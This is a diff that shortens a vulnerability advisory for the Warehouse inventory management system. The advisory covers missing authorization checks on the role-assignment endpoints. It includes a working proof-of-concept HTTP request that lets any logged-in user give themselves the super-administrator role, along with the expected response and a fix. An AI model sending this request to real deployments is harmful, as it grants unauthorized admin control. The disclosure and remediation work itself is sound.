@@ -1,25 +1,24 @@
-# Warehouse — Arbitrary User Role Assignment (WH-VULN-003)
+# Warehouse — Arbitrary Role Assignment (WH-VULN-003)
 
 | Field | Value |
 |-------|-------|
-| **Vendor** | yeqifu |
-| **Product** | Warehouse 仓库管理系统 |
-| **Version** | 0.0.1-SNAPSHOT |
-| **Type** | Improper Access Control |
-| **CWE** | CWE-269 |
-| **Authentication** | Low — any authenticated user |
+| Vendor | yeqifu |
+| Product | Warehouse |
+| Version | 0.0.1-SNAPSHOT |
+| Type | Improper Access Control |
+| CWE | CWE-269 |
+| Auth | Any logged-in user |
 
 ## Summary
 
-`saveUserRole(Integer uid, Integer[] ids)` and `saveRolePermission(Integer rid, Integer[] ids)` have no authorization checks. A normal user can assign role id=1 ("超级管理员") to themselves.
+`saveUserRole` / `saveRolePermission` have no authz. A normal user can attach role id=1 (超级管理员) to themselves.
 
-## Vulnerable code
+## Code
 
-**File:** `UserController.java:255-264`, `RoleController.java:161-165`
+`UserController.saveUserRole`, `RoleController.saveRolePermission`.  
+`sys_role` id=1 = super admin (see `warehouse.sql`).
 
-**Database:** `warehouse.sql` — `sys_role` id=1 is "超级管理员".
-
-## Proof of Concept
+## PoC
 
 ```http
 POST /user/saveUserRole?uid=4&ids=1 HTTP/1.1
@@ -30,15 +29,15 @@ Connection: close
 
 ```
 
-**Expected:** `{"code":200,"msg":"分配成功"}`
+Expected: `{"code":200,"msg":"分配成功"}`
 
 ## Impact
 
-Role-based access control bypass; combined with WH-VULN-001 grants full administrative capabilities.
+RBAC bypass. Stacks with WH-VULN-001 for full admin.
 
-## Remediation
+## Fix
 
-`@RequiresPermissions("user:selectRole")`; validate that operator may manage target `uid`.
+`@RequiresPermissions("user:selectRole")`. Restrict which `uid` the caller may edit.
 
 ## References
 
